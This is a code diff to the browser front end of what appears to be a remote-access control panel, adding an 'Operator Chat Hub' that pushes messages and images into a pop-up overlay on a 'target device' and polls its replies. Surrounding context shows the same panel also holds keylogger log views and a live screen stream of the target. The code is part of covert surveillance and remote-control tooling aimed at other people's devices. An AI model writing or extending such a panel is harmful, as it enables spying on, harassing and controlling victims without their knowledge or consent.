@@ -1263,6 +1263,93 @@ if (document.readyState === "loading") {
   convertAllTimestamps();
 }
 
+// Target Operator Chat Hub
+let lastOperatorChatCount = -1;
+async function refreshOperatorChatHistory() {
+  try {
+    const res = await fetch("/ghost/chat/history");
+    if (res.ok) {
+      const list = await res.json();
+      if (list && Array.isArray(list) && list.length !== lastOperatorChatCount) {
+        lastOperatorChatCount = list.length;
+        const box = document.getElementById("chat-thread-container");
+        if (!box) return;
+        box.innerHTML = "";
+        if (list.length === 0) {
+          box.innerHTML = "[STANDBY] Type a message below to pop up live CRT chat box on target screen...";
+          return;
+        }
+        list.forEach(m => {
+          let div = document.createElement("div");
+          let isOp = m.sender === "operator";
+          div.style.cssText = "padding:8px 12px; border-radius:10px; max-width:80%; font-size:0.8rem; word-break:break-word; " +
+            (isOp ? "align-self:flex-end; background:rgba(0,242,255,0.12); border:1px solid rgba(0,242,255,0.3); color:#00f2ff;" :
+                    "align-self:flex-start; background:rgba(57,255,20,0.12); border:1px solid rgba(57,255,20,0.3); color:#39ff14;");
+          let tag = document.createElement("div");
+          tag.style.cssText = "font-size:0.6rem; font-weight:bold; margin-bottom:4px; opacity:0.8;";
+          tag.innerText = isOp ? "OPERATOR (YOU)" : "TARGET DEVICE";
+          div.appendChild(tag);
+          if (m.text) { let t = document.createElement("div"); t.innerText = m.text; div.appendChild(t); }
+          if (m.image) {
+            let img = document.createElement("img");
+            img.src = m.image;
+            img.style.cssText = "max-width:100%; max-height:180px; border-radius:6px; margin-top:6px; display:block; border:1px solid rgba(255,255,255,0.2);";
+            div.appendChild(img);
+          }
+          box.appendChild(div);
+        });
+        box.scrollTop = box.scrollHeight;
+      }
+    }
+  } catch (e) {}
+}
+
+function sendOperatorMessage() {
+  const inEl = document.getElementById("operator-msg-input");
+  if (!inEl) return;
+  const txt = inEl.value.trim();
+  if (txt) {
+    fetch("/ghost/chat/send", {
+      method: "POST",
+      headers: { "Content-Type": "application/x-www-form-urlencoded" },
+      body: "text=" + encodeURIComponent(txt)
+    }).then(() => {
+      inEl.value = "";
+      setTimeout(refreshOperatorChatHistory, 150);
+    });
+  }
+}
+
+function sendOperatorImage(el) {
+  if (el.files && el.files[0]) {
+    let reader = new FileReader();
+    reader.onload = function(e) {
+      let base64Img = e.target.result;
+      fetch("/ghost/chat/send", {
+        method: "POST",
+        headers: { "Content-Type": "application/x-www-form-urlencoded" },
+        body: "image=" + encodeURIComponent(base64Img)
+      }).then(() => {
+        el.value = "";
+        setTimeout(refreshOperatorChatHistory, 200);
+      });
+    };
+    reader.readAsDataURL(el.files[0]);
+  }
+}
+
+function closeTargetChatOverlay() {
+  fetch("/ghost/chat/close").then(() => showToast("TARGET_CHAT_CLOSED"));
+}
+
+function clearTargetChatHistory() {
+  fetch("/ghost/chat/clear").then(() => {
+    lastOperatorChatCount = -1;
+    refreshOperatorChatHistory();
+    showToast("CHAT_HISTORY_CLEARED");
+  });
+}
+
 // Keylogger Terminal Logs
 async function refreshGhostLogs() {
   try {
@@ -2093,8 +2180,10 @@ document.addEventListener("DOMContentLoaded", () => {
   if (document.getElementById("ghost-status-card") || document.getElementById("ghost-screen-stream")) {
     checkGhostStatus();
     refreshGhostLogs();
+    refreshOperatorChatHistory();
     setInterval(checkGhostStatus, 2000);
     setInterval(refreshGhostLogs, 2000);
+    setInterval(refreshOperatorChatHistory, 1000);
   }
 
   if (document.getElementById("live-indicator")) {
